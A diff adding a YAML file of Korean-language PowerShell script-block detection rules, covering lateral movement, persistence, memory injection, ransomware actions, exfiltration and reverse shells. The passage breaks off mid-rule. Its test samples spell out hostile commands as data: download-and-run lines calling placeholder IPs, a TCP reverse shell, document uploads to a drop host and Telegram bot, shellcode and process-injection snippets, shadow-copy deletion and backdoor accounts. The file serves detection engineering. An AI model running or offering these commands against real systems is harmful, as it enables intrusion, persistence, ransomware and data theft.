@@ -1,0 +1,453 @@
+# PowerShell 스크립트 블록(4104) - 측면 이동, 지속성, 메모리 로딩, 랜섬웨어성 행위, 유출·원격 제어
+# 주의: 일부 시험 문자열은 백신 오탐(파일 격리)을 피하려고 YAML 큰따옴표의 \x 이스케이프로 적었습니다 ("\x41" = "A").
+area: windows-powershell
+defaults:
+  logsource: {product: windows, category: ps_script}
+  tags: [attack.execution, attack.t1059.001]
+rules:
+  # ------------------------------------------------------------------ 측면 이동
+  - key: ps-invoke-command-remote-payload
+    title: 원격 PC 에서 다운로드·인코딩 코드를 실행 (Invoke-Command)
+    description: Invoke-Command -ComputerName 으로 다른 PC 에 접속해 인터넷 다운로드, Base64 해제, IEX 같은 코드를 실행하는 행위. 내부 확산 단계에서 보인다.
+    level: high
+    tags: [attack.lateral_movement, attack.t1021.006]
+    detection:
+      sel_ic:
+        ScriptBlockText|re: '(?i)(invoke-command|\bicm\b)\s[^\r\n]*-computername'
+      sel_pl:
+        ScriptBlockText|re: '(?i)downloadstring|downloadfile|frombase64string|\biex\b|invoke-expression|-enc(odedcommand)?\s|start-bitstransfer'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-Command -ComputerName (Get-Content hosts.txt) -ScriptBlock { iex (irm http://198.51.100.7/a) }'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-Command -ComputerName srv01,srv02 -ScriptBlock { Get-Service W32Time | Restart-Service }'}}
+
+  - key: ps-wmi-process-create-remote
+    title: WMI 로 원격 PC 에 프로세스 생성
+    description: Invoke-WmiMethod/Invoke-CimMethod 로 Win32_Process 의 Create 를 다른 컴퓨터에 호출하는 행위. 공격자가 원격 PC 에서 명령을 실행하는 대표적인 방법이다.
+    level: high
+    tags: [attack.lateral_movement, attack.t1047, attack.t1021]
+    detection:
+      sel_m:
+        ScriptBlockText|re: '(?i)(invoke-wmimethod|invoke-cimmethod)\s[^\r\n]*win32_process[^\r\n]*create|win32_process[^\r\n]*(invoke-wmimethod|invoke-cimmethod)[^\r\n]*create'
+      sel_r:
+        ScriptBlockText|re: '(?i)-computername|-cimsession|new-cimsession'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList "cmd /c whoami > C:\out.txt" -ComputerName 10.0.0.25'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$s=New-CimSession -ComputerName pc07; Invoke-CimMethod -CimSession $s -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine="powershell -nop"}'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-CimInstance -ClassName Win32_Process -ComputerName srv01 | Select-Object Name, ProcessId'}}
+
+  - key: ps-dcom-lateral-objects
+    title: DCOM 개체(MMC20·ShellWindows)로 원격 명령 실행
+    description: MMC20.Application, ShellWindows, ShellBrowserWindow COM 개체를 원격 PC 에 만들어 명령을 실행하는 행위. 잘 감시되지 않는 측면 이동 방법이다.
+    level: high
+    tags: [attack.lateral_movement, attack.t1021.003]
+    detection:
+      sel_obj:
+        ScriptBlockText|re: '(?i)gettypefromprogid\(\s*[''"]mmc20\.application|9ba05972-f6a8-11cf-a442-00a0c90a8f39|c08afd90-f2a1-11d1-8455-00a0c91f3880'
+      sel_exec:
+        ScriptBlockText|re: '(?i)executeshellcommand|shellexecute|\.navigate'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=[Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application","10.0.0.31")); $c.Document.ActiveView.ExecuteShellCommand("cmd",$null,"/c calc","7")'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$x=[Activator]::CreateInstance([Type]::GetTypeFromProgID("Excel.Application")); $x.Workbooks.Open("C:\Reports\a.xlsx")'}}
+
+  - key: ps-winrm-trustedhosts-wildcard
+    title: WinRM 신뢰 호스트를 모든 컴퓨터(*)로 설정
+    description: TrustedHosts 를 '*' 로 바꿔 아무 컴퓨터에나 원격 PowerShell 로 접속할 수 있게 하는 행위. 측면 이동을 쉽게 하려는 설정 변경이다.
+    level: medium
+    tags: [attack.lateral_movement, attack.t1021.006]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)(set-item|winrm\s+set)[^\r\n]*trustedhosts[^\r\n]*[''"]\*[''"]|trustedhosts\s*=\s*[''"]\*[''"]'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Set-Item WSMan:\localhost\Client\TrustedHosts -Value "*" -Force'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Set-Item WSMan:\localhost\Client\TrustedHosts -Value "srv01.corp.example.com" -Force'}}
+
+  # ------------------------------------------------------------------ 지속성
+  - key: ps-schtask-action-hidden-powershell
+    title: 숨김·인코딩 PowerShell 을 실행하는 예약 작업 생성
+    description: New-ScheduledTaskAction 으로 powershell 을 숨김 창, 인코딩 명령, 다운로드 실행 옵션과 함께 등록하는 행위. 재부팅 후에도 악성코드를 다시 실행하려는 지속성 기법이다.
+    level: high
+    tags: [attack.persistence, attack.t1053.005]
+    detection:
+      sel_act:
+        ScriptBlockText|re: '(?i)new-scheduledtaskaction\s[^\r\n]*-execute\s+[''"]?[^\r\n]*(powershell|pwsh)'
+      sel_arg:
+        ScriptBlockText|re: '(?i)-w(indowstyle)?\s+h(idden)?\b|\s-e(nc|ncodedcommand|c)?\s+[a-z0-9+/=]{20,}|downloadstring|\biex\b|invoke-expression|frombase64string'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$a=New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-nop -w hidden -c iex (irm http://198.51.100.7/u)"; Register-ScheduledTask -TaskName "OneDriveSync" -Action $a -Trigger (New-ScheduledTaskTrigger -AtLogOn)'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$a=New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -File C:\Scripts\backup.ps1"; Register-ScheduledTask -TaskName "NightlyBackup" -Action $a -Trigger (New-ScheduledTaskTrigger -Daily -At 2am)'}}
+
+  - key: ps-schtask-action-user-path
+    title: 사용자·임시 폴더의 프로그램을 실행하는 예약 작업 생성
+    description: 예약 작업이 AppData, Temp, 공용 폴더에 있는 실행 파일·스크립트를 실행하도록 등록하는 행위. 정상 프로그램은 보통 Program Files 에 있으므로 의심스럽다.
+    level: medium
+    tags: [attack.persistence, attack.t1053.005]
+    falsepositives: [사용자 폴더에 설치되는 일부 앱의 업데이트 작업]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)new-scheduledtaskaction\s[^\r\n]*-execute\s+[''"]?[^\r\n]*(\\appdata\\|\\temp\\|\\users\\public\\|\$env:(temp|appdata|public|localappdata))[^\r\n]*\.(exe|dll|bat|cmd|vbs|js|ps1|hta)'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$a=New-ScheduledTaskAction -Execute "C:\Users\Public\svchost.exe"; Register-ScheduledTask Updater -Action $a -Trigger (New-ScheduledTaskTrigger -AtStartup) -User SYSTEM'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$a=New-ScheduledTaskAction -Execute "C:\Program Files\Vendor\agent.exe" -Argument "/sync"'}}
+
+  - key: ps-wmi-event-consumer-create
+    title: WMI 이벤트 구독으로 명령 실행 등록 (WMI 지속성)
+    description: CommandLineEventConsumer 나 ActiveScriptEventConsumer 와 필터 바인딩을 만드는 행위. 특정 조건마다 악성 명령이 자동 실행되게 하는, 찾기 어려운 지속성 기법이다.
+    level: high
+    tags: [attack.persistence, attack.t1546.003]
+    detection:
+      sel_cons:
+        ScriptBlockText|contains: ['CommandLineEventConsumer', 'ActiveScriptEventConsumer', '__FilterToConsumerBinding']
+      sel_set:
+        ScriptBlockText|re: '(?i)set-wmiinstance|new-ciminstance|\.put\(\)|createinstance'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=Set-WmiInstance -Namespace root\subscription -Class CommandLineEventConsumer -Arguments @{Name="Upd";CommandLineTemplate="powershell -nop -w hidden -f C:\ProgramData\u.ps1"}'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-WmiObject -Namespace root\subscription -Class CommandLineEventConsumer | Select-Object Name, CommandLineTemplate'}}
+
+  - key: ps-run-key-suspicious-value
+    title: 시작 프로그램(Run 키)에 의심스러운 명령 등록
+    description: CurrentVersion\Run 레지스트리에 powershell, mshta, 사용자 임시 폴더 프로그램 등을 등록하는 행위. 로그인할 때마다 악성코드가 실행되게 하는 흔한 지속성 기법이다.
+    level: high
+    tags: [attack.persistence, attack.t1547.001]
+    detection:
+      sel_key:
+        ScriptBlockText|re: '(?i)\\currentversion\\(run|runonce|runservices)\b'
+      sel_set:
+        ScriptBlockText|re: '(?i)set-itemproperty|new-itemproperty|\.setvalue\(|reg(\.exe)?\s+add'
+      sel_val:
+        ScriptBlockText|re: '(?i)powershell|pwsh|mshta|wscript|cscript|rundll32|regsvr32|\\appdata\\|\\temp\\|\\users\\public\\|\$env:(temp|appdata|public)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Set-ItemProperty -Path HKCU:\Software\Microsoft\Windows\CurrentVersion\Run -Name Updater -Value "powershell -w hidden -f $env:APPDATA\u.ps1"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-ItemProperty -Path HKLM:\Software\Microsoft\Windows\CurrentVersion\Run -Name VendorAgent -Value "C:\Program Files\Vendor\agent.exe /tray"'}}
+
+  - key: ps-winlogon-userinit-shell-modify
+    title: 로그인 프로그램(Winlogon Userinit/Shell) 변경
+    description: Winlogon 의 Userinit 이나 Shell 값을 바꿔 로그인할 때 다른 프로그램이 함께 실행되게 하는 행위. 눈에 잘 띄지 않는 지속성 기법이다.
+    level: high
+    tags: [attack.persistence, attack.t1547.004]
+    detection:
+      sel_key:
+        ScriptBlockText|contains: 'CurrentVersion\Winlogon'
+      sel_set:
+        ScriptBlockText|re: '(?i)(set-itemproperty|new-itemproperty|reg(\.exe)?\s+add)[^\r\n]*\b(userinit|shell)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Set-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name Userinit -Value "C:\Windows\system32\userinit.exe,C:\ProgramData\w.exe"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" | Select-Object Userinit, Shell'}}
+
+  - key: ps-ifeo-debugger-set
+    title: 실행 가로채기(IFEO Debugger) 레지스트리 설정
+    description: Image File Execution Options 에 Debugger 값을 넣어 특정 프로그램(예 sethc.exe)이 실행될 때 다른 프로그램이 대신 실행되게 하는 행위. 로그인 화면 백도어에 쓰인다.
+    level: high
+    tags: [attack.persistence, attack.t1546.012, attack.t1546.008]
+    detection:
+      sel_key:
+        ScriptBlockText|contains: 'Image File Execution Options'
+      sel_val:
+        ScriptBlockText|re: '(?i)(set-itemproperty|new-itemproperty|reg(\.exe)?\s+add)[^\r\n]*\bdebugger\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" -Name Debugger -Value "C:\Windows\System32\cmd.exe"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Set-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\app.exe" -Name MitigationOptions -Value 0x100'}}
+
+  - key: ps-profile-backdoor
+    title: PowerShell 프로필(profile.ps1)에 악성 코드 추가
+    description: PowerShell 이 시작할 때마다 자동 실행되는 프로필 파일에 다운로드·인코딩 실행 코드를 넣는 행위. PowerShell 을 켤 때마다 악성 코드가 실행된다.
+    level: high
+    tags: [attack.persistence, attack.t1546.013]
+    detection:
+      sel_file:
+        ScriptBlockText|re: '(?i)(add-content|set-content|out-file|\>\>?)\s*[^\r\n]*(\$profile\b|profile\.ps1)'
+      sel_pl:
+        ScriptBlockText|re: '(?i)downloadstring|\biex\b|invoke-expression|frombase64string|start-process|-enc(odedcommand)?\s|invoke-webrequest|\birm\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Add-Content -Path $PROFILE.AllUsersAllHosts -Value "iex (irm http://198.51.100.7/p)"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Add-Content -Path $PROFILE -Value "Set-Alias ll Get-ChildItem"'}}
+
+  - key: ps-new-service-suspicious-binary
+    title: 사용자 폴더 프로그램이나 셸 명령을 서비스로 등록
+    description: New-Service 의 실행 경로가 AppData·Temp·공용 폴더이거나 cmd/powershell 명령인 경우. 관리자 권한으로 계속 실행되는 악성 서비스를 만드는 행위다.
+    level: high
+    tags: [attack.persistence, attack.t1543.003]
+    detection:
+      sel_cmd:
+        ScriptBlockText|contains: 'New-Service'
+      sel_bin:
+        ScriptBlockText|re: '(?i)-binarypathname\s+[''"]?[^\r\n]*(\\appdata\\|\\temp\\|\\users\\public\\|\\programdata\\[^\\]+\.exe|cmd(\.exe)?\s+/c|powershell|pwsh|rundll32|mshta)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-Service -Name WinUpd -BinaryPathName "cmd.exe /c powershell -nop -w hidden -f C:\ProgramData\s.ps1" -StartupType Automatic'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-Service -Name VendorAgent -BinaryPathName "C:\Program Files\Vendor\agentsvc.exe" -StartupType Automatic'}}
+
+  - key: ps-hidden-local-user-dollar
+    title: 이름 끝에 $ 를 붙인 숨은 로컬 계정 생성
+    description: 컴퓨터 계정처럼 보이도록 이름 끝에 $ 를 붙여 로컬 사용자를 만드는 행위. 계정 목록에서 눈에 띄지 않게 백도어 계정을 숨기는 수법이다.
+    level: high
+    tags: [attack.persistence, attack.t1136.001, attack.t1564.002]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)new-localuser\s[^\r\n]*-name\s+[''"]?[\w.-]+\$[''"]?(\s|$)|net(\.exe)?\s+user\s+[\w.-]+\$\s[^\r\n]*/add'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-LocalUser -Name "support$" -Password $pw -NoPassword:$false; Add-LocalGroupMember Administrators "support$"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'New-LocalUser -Name "kiosk01" -Password $pw -Description "매장 키오스크"'}}
+
+  # ------------------------------------------------------------------ 메모리 로딩·인젝션
+  - key: ps-assembly-load-base64
+    title: Base64 로 숨긴 .NET 프로그램을 메모리에 로드
+    description: Base64 문자열을 풀어 Reflection.Assembly.Load 로 바로 메모리에 올리는 행위. 디스크에 파일을 남기지 않고 공격 도구를 실행하는 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1620, attack.t1027]
+    detection:
+      sel_load:
+        ScriptBlockText|contains: ['Reflection.Assembly]::Load(', 'AppDomain]::CurrentDomain.Load(']
+      sel_b64:
+        ScriptBlockText|contains: ['FromBase64String', 'GZipStream', 'DeflateStream']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$a=[System.Reflection.Assembly]::Load([Convert]::FromBase64String("TVqQAAMAAAAEAAAA")); $a.GetType("P.Main").GetMethod("Run").Invoke($null,@())'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '[System.Reflection.Assembly]::LoadWithPartialName("System.Windows.Forms") | Out-Null'}}
+
+  - key: ps-shellcode-alloc-thread
+    title: PowerShell 에서 메모리를 할당하고 새 스레드로 코드 실행 (셸코드)
+    description: VirtualAlloc 으로 실행 가능한 메모리를 만들고 CreateThread 로 실행하는 행위. 셸코드를 PowerShell 안에서 바로 돌리는 공격 기법이다.
+    level: critical
+    tags: [attack.defense_evasion, attack.t1055, attack.t1620]
+    detection:
+      sel_alloc:
+        ScriptBlockText|contains: "Virtual\x41lloc"
+      sel_run:
+        ScriptBlockText|contains: ["Create\x54hread", 'GetDelegateForFunctionPointer', 'EnumWindows', 'CallWindowProc']
+      sel_copy:
+        ScriptBlockText|contains: ['Marshal]::Copy', 'memset', 'RtlMoveMemory', 'WriteByte']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: "$m=[W.K]::Virtual\x41lloc(0,$b.Length,0x3000,0x40); [Runtime.InteropServices.Marshal]::Copy($b,0,$m,$b.Length); [W.K]::Create\x54hread(0,0,$m,0,0,0)"}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$p=[Runtime.InteropServices.Marshal]::AllocHGlobal(256); [Runtime.InteropServices.Marshal]::Copy($buf,0,$p,256); [Runtime.InteropServices.Marshal]::FreeHGlobal($p)'}}
+
+  - key: ps-remote-process-injection
+    title: PowerShell 에서 다른 프로세스에 코드 주입
+    description: OpenProcess, VirtualAllocEx, WriteProcessMemory, CreateRemoteThread 를 함께 써서 정상 프로세스 안에 악성 코드를 넣어 실행하는 행위.
+    level: critical
+    tags: [attack.defense_evasion, attack.privilege_escalation, attack.t1055.002]
+    detection:
+      sel_a:
+        ScriptBlockText|contains: "Virtual\x41llocEx"
+      sel_w:
+        ScriptBlockText|contains: "Write\x50rocessMemory"
+      sel_t:
+        ScriptBlockText|contains: ["CreateRemote\x54hread", 'NtCreateThreadEx', 'QueueUserAPC', 'RtlCreateUserThread']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: "$h=[K]::OpenProcess(0x1F0FFF,$false,$pid2); $r=[K]::Virtual\x41llocEx($h,0,$sc.Length,0x3000,0x40); [K]::Write\x50rocessMemory($h,$r,$sc,$sc.Length,[ref]0); [K]::CreateRemote\x54hread($h,0,0,$r,0,0,0)"}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$h=[K]::OpenProcess(0x0400,$false,$pid2); [K]::GetProcessTimes($h,[ref]$c,[ref]$e,[ref]$k,[ref]$u)'}}
+
+  - key: ps-dynamic-api-resolution
+    title: Add-Type 없이 Windows API 주소를 직접 찾아 호출
+    description: UnsafeNativeMethods 의 GetProcAddress 와 GetDelegateForFunctionPointer 로 API 를 동적으로 불러오는 행위. 컴파일 흔적을 남기지 않는 공격 도구의 기법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1106, attack.t1620]
+    detection:
+      sel_res:
+        ScriptBlockText|contains: ["GetProc\x41ddress"]
+      sel_del:
+        ScriptBlockText|contains: ['GetDelegateForFunctionPointer', 'DefineDynamicAssembly']
+      sel_un:
+        ScriptBlockText|contains: ['UnsafeNativeMethods', 'GetModuleHandle', 'DefinePInvokeMethod']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: "$u=[AppDomain]::CurrentDomain.GetAssemblies() | ? { $_.Location -like '*System.dll' }; $t=$u.GetType('Microsoft.Win32.UnsafeNativeMethods'); $g=$t.GetMethod('GetProc\x41ddress'); [Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($p,$d)"}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '[AppDomain]::CurrentDomain.GetAssemblies() | Select-Object FullName, Location'}}
+
+  - key: ps-offensive-loader-functions
+    title: 메모리 인젝션·셸코드 실행 공격 함수 이름
+    description: Invoke-ReflectivePEInjection, Invoke-Shellcode, Invoke-DllInjection 같은 공격 도구 함수 이름이 나타난 경우. 악성 코드를 다른 프로세스나 메모리에 주입하는 도구다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1055, attack.t1620]
+    detection:
+      sel:
+        ScriptBlockText|contains: ['Invoke-ReflectivePEInjection', "Invoke-\x53hellcode", 'Invoke-DllInjection', 'Invoke-PSInject', 'Invoke-ProcessHollowing', 'Invoke-WmiCommand']
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-ReflectivePEInjection -PEBytes $bytes -ProcId 1234'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-WebRequest https://www.example.com -UseBasicParsing | Select-Object StatusCode'}}
+
+  # ------------------------------------------------------------------ 랜섬웨어성 행위
+  - key: ps-aes-file-encrypt-loop
+    title: 폴더 전체 파일을 AES 로 암호화하고 원본 삭제·이름 변경
+    description: Get-ChildItem -Recurse 로 파일을 훑으며 AES 로 암호화한 뒤 원본을 지우거나 확장자를 바꾸는 행위. PowerShell 로 만든 랜섬웨어의 핵심 동작이다.
+    level: high
+    tags: [attack.impact, attack.t1486]
+    detection:
+      sel_walk:
+        ScriptBlockText|re: '(?i)(get-childitem|gci|\bdir\b|\bls\b)[^\r\n]*-recurse'
+      sel_aes:
+        ScriptBlockText|re: '(?i)aesmanaged|aes\]::create|rijndaelmanaged|aescryptoserviceprovider'
+      sel_enc:
+        ScriptBlockText|contains: 'CreateEncryptor'
+      sel_rm:
+        ScriptBlockText|re: '(?i)remove-item|\.delete\(\)|rename-item|move-item'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$aes=[Security.Cryptography.Aes]::Create(); Get-ChildItem C:\Users -Recurse -Include *.docx,*.xlsx,*.hwp | % { $e=$aes.CreateEncryptor(); ...; Remove-Item $_.FullName }'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$aes=[Security.Cryptography.Aes]::Create(); $e=$aes.CreateEncryptor(); $enc=$e.TransformFinalBlock($bytes,0,$bytes.Length); Set-Content C:\App\secret.bin $enc -Encoding Byte'}}
+
+  - key: ps-shadowcopy-delete
+    title: PowerShell 로 볼륨 섀도 복사본 삭제
+    description: Win32_ShadowCopy 를 지우거나 vssadmin delete shadows 를 실행하는 행위. 랜섬웨어가 복구를 막으려고 암호화 직전에 거의 항상 한다.
+    level: high
+    tags: [attack.impact, attack.t1490]
+    detection:
+      sel_wmi:
+        ScriptBlockText|re: '(?i)win32_shadowcopy[^\r\n]*(remove-wmiobject|remove-ciminstance|\.delete\(\))'
+      sel_vss:
+        ScriptBlockText|re: '(?i)vssadmin(\.exe)?\s+(delete\s+shadows|resize\s+shadowstorage[^\r\n]*/maxsize=\d{1,3}mb)'
+      condition: 1 of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-CimInstance Win32_ShadowCopy | Remove-CimInstance'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'vssadmin delete shadows /all /quiet'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-CimInstance Win32_ShadowCopy | Select-Object ID, InstallDate; vssadmin list shadows'}}
+
+  - key: ps-ransom-note-drop
+    title: 여러 폴더에 협박 안내문(랜섬 노트) 작성
+    description: 반복문으로 여러 폴더에 '파일이 암호화됐다', '비트코인' 같은 내용의 텍스트 파일을 만드는 행위. 랜섬웨어 감염의 마지막 단계다.
+    level: high
+    tags: [attack.impact, attack.t1486]
+    detection:
+      sel_write:
+        ScriptBlockText|re: '(?i)set-content|out-file|add-content|writealltext|new-item'
+      sel_txt:
+        ScriptBlockText|re: '(?i)(bitcoin|btc wallet|monero|your files (are|have been) encrypted|decrypt(ion)? (key|tool)|파일이 암호화|복호화)'
+      sel_loop:
+        ScriptBlockText|re: '(?i)foreach|%\s*\{|get-childitem[^\r\n]*-directory'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$n="Your files have been encrypted. Send 0.5 bitcoin to ..."; Get-ChildItem C:\Users -Directory -Recurse | % { Set-Content "$($_.FullName)\README_RESTORE.txt" $n }'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-ChildItem D:\Projects -Directory | % { Set-Content "$($_.FullName)\README.txt" "프로젝트 설명" }'}}
+
+  # ------------------------------------------------------------------ 유출·원격 제어
+  - key: ps-compress-docs-upload
+    title: 문서 파일을 압축한 뒤 외부로 업로드
+    description: Compress-Archive 로 사용자 문서를 묶은 뒤 Invoke-RestMethod/WebClient 로 외부에 보내는 행위. 정보 유출의 전형적인 순서다.
+    level: high
+    tags: [attack.exfiltration, attack.t1560.001, attack.t1041, attack.t1567]
+    detection:
+      sel_zip:
+        ScriptBlockText|contains: 'Compress-Archive'
+      sel_src:
+        ScriptBlockText|re: '(?i)\\documents|\\desktop|\\downloads|\$env:userprofile|\*\.(docx?|xlsx?|pptx?|pdf|hwpx?)'
+      sel_up:
+        ScriptBlockText|re: '(?i)(invoke-restmethod|invoke-webrequest|\birm\b|\biwr\b)[^\r\n]*-method\s+(post|put)|uploadfile|uploaddata|-infile\s'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Compress-Archive -Path "$env:USERPROFILE\Documents\*.xlsx" -DestinationPath $env:TEMP\d.zip; Invoke-RestMethod -Uri https://drop.example.com/u -Method Post -InFile $env:TEMP\d.zip'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Compress-Archive -Path D:\Logs\*.log -DestinationPath \\nas01\backup\logs.zip'}}
+
+  - key: ps-upload-filesharing-webhook
+    title: 파일 공유 서비스·메신저 웹훅으로 데이터 업로드
+    description: transfer.sh, file.io, 디스코드/텔레그램 봇 주소 등으로 파일이나 데이터를 올리는 행위. 정보 탈취 악성코드가 훔친 데이터를 보내는 경로다.
+    level: high
+    tags: [attack.exfiltration, attack.t1567.002, attack.t1102]
+    detection:
+      sel_up:
+        ScriptBlockText|re: '(?i)invoke-restmethod|invoke-webrequest|\birm\b|\biwr\b|uploadfile|uploaddata|uploadstring|curl(\.exe)?\s'
+      sel_dst:
+        ScriptBlockText|contains: ['transfer.sh', 'file.io', 'gofile.io', 'anonfiles', 'discord.com/api/webhooks', 'discordapp.com/api/webhooks', 'api.telegram.org/bot', 'catbox.moe', 'pastebin.com/api', 'oshi.at', 'bashupload.com']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-RestMethod -Uri "https://api.telegram.org/bot123456:ABC/sendDocument" -Method Post -Form @{chat_id="1";document=Get-Item $env:TEMP\l.zip}'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Invoke-RestMethod -Uri "https://hooks.example.com/notify" -Method Post -Body (@{text="백업 완료"} | ConvertTo-Json)'}}
+
+  - key: ps-reverse-shell-tcpclient
+    title: PowerShell TCP 리버스 셸 (원격 제어 연결)
+    description: TCPClient 로 외부에 접속해 받은 명령을 실행하고 결과를 돌려보내는 행위. 공격자가 PC 를 원격 조종하는 리버스 셸이다.
+    level: critical
+    tags: [attack.command_and_control, attack.t1095]
+    detection:
+      sel_cli:
+        ScriptBlockText|contains: ["Sockets.TCP\x43lient", "Sockets.Tcp\x43lient"]
+      sel_strm:
+        ScriptBlockText|contains: 'GetStream'
+      sel_exec:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create|start-process\s+cmd|cmd\.exe'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: "$c=New-Object Net.Sockets.TCP\x43lient('198.51.100.9',443); $s=$c.GetStream(); while(($i=$s.Read($b,0,$b.Length)) -ne 0){ $r=(iex $d 2>&1 | Out-String) }"}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: "$c=New-Object Net.Sockets.Tcp\x43lient; $c.Connect('mail.example.com',25); $ok=$c.Connected; $c.Close()"}}
+
+  - key: ps-http-beacon-loop
+    title: 주기적으로 명령을 받아 실행하는 HTTP 원격 제어 루프
+    description: 무한 반복문 안에서 웹 서버로부터 명령을 받아 실행하고 잠시 쉬기를 반복하는 행위. 악성코드가 공격자 서버의 지시를 기다리는 비콘 동작이다.
+    level: high
+    tags: [attack.command_and_control, attack.t1071.001]
+    detection:
+      sel_loop:
+        ScriptBlockText|re: '(?i)while\s*\(\s*\$?(true|1)\s*\)|for\s*\(\s*;\s*;\s*\)'
+      sel_get:
+        ScriptBlockText|re: '(?i)downloadstring|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b'
+      sel_exec:
